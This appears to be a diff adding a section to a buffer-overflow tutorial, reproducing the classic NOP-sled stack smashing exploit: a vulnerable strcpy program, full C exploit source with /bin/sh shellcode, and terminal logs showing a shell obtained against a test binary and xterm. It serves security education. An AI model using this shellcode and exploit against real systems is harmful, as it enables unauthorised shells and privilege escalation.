@@ -130,6 +130,98 @@ If we are lucky and the return address points anywhere in the string of NOPs, th
 
 ![](https://github.com/kkli08/Buffer-Overflow/assets/77185597/522160be-d346-4431-80ca-9dc14f02e591)
 
-# III Exploit
+# III Exploit (NOP)
+```c
+// vulnerable.c
+void main(int argc, char *argv[]) {
+    char buffer[512];
+    if (argc > 1) strcpy(buffer,argv[1]);
+}
+```
+```c
+#include <stdlib.h>
+#define DEFAULT_OFFSET 0 
+#define DEFAULT_BUFFER_SIZE 512 
+#define NOP 0x90
+char shellcode[] = 
+    "\xeb\x1f\x5e\x89\x76\x08\x31\xc0\x88\x46\x07\x89\x46\x0c\xb0\x0b" 
+    "\x89\xf3\x8d\x4e\x08\x8d\x56\x0c\xcd\x80\x31\xdb\x89\xd8\x40\xcd" 
+    "\x80\xe8\xdc\xff\xff\xff/bin/sh";
 
+unsigned long get_sp(void) {
+    __asm__("movl %esp,%eax"); 
+}
+
+void main(int argc, char *argv[]) {
+    char *buff, *ptr;
+    long *addr_ptr, addr;
+    int offset=DEFAULT_OFFSET, bsize=DEFAULT_BUFFER_SIZE; 
+    int i;
+
+    if (argc > 1) bsize = atoi(argv[1]); 
+    if (argc > 2) offset = atoi(argv[2]);
+
+    if (!(buff = malloc(bsize))) { 
+        printf("Can't allocate memory.\n");
+        exit(0); 
+    }
+
+    addr = get_sp() - offset; 
+    printf("Using address: 0x%x\n", addr);
+
+    ptr = buff;
+    addr_ptr = (long *) ptr;
+    for (i = 0; i < bsize; i+=4)
+        *(addr_ptr++) = addr;
+
+    for (i = 0; i < bsize/2; i++) 
+        buff[i] = NOP;
+
+    ptr = buff + ((bsize/2) - (strlen(shellcode)/2)); 
+    for (i = 0; i < strlen(shellcode); i++)
+        *(ptr++) = shellcode[i]; buff[bsize - 1] = '\0';
+
+    memcpy(buff,"EGG=",4); 
+    putenv(buff); 
+    system("/bin/bash");
+}
+```
+A good selection for our buffer size is about 100 bytes more than the size of the buffer we are trying to overflow. This will place our code at the end of the buffer we are trying to overflow, giving a lot of space for the NOPs, but still overwriting the return address with the address we guessed. The buffer we are trying to overflow is 512 bytes long, so we'll use 612. Let's try to overflow our test program with our new exploit:
+```c
+==========================================================
+[aleph1]$ ./exploit3 612 
+Using address: 0xbffffdb4    
+[aleph1]$ ./vulnerable $EGG 
+$
+
+==========================================================
+```
+This change has improved our chances a hundredfold. Let's try it now on a real case of a buffer overflow. We'll use for our demonstration the buffer overflow on the Xt library. For our example, we'll use xterm (all programs linked with the Xt library are vulnerable). You must be running an X server and allow connections to it from the localhost. Set your DISPLAY variable accordingly.
+```c
+==========================================================
+[aleph1]$ export DISPLAY=:0.0
+[aleph1]$ ./exploit3 1124
+Using address: 0xbffffdb4
+[aleph1]$ /usr/X11R6/bin/xterm -fg $EGG 
+^C
+[aleph1]$ exit
+[aleph1]$ ./exploit3 2148 100
+Using address: 0xbffffd48
+[aleph1]$ /usr/X11R6/bin/xterm -fg $EGG
+....
+Warning: some arguments in previous message were lost 
+Illegal instruction
+[aleph1]$ exit
+.
+.
+.
+[aleph1]$ ./exploit4 2148 600
+Using address: 0xbffffb54
+[aleph1]$ /usr/X11R6/bin/xterm -fg $EGG
+Warning: some arguments in previous message were lost 
+bash$
+
+==========================================================
+```
+Less than a dozen tries and we found the magic numbers. If xterm were installed suid root this would now be a root shell.
 # IV Exploit
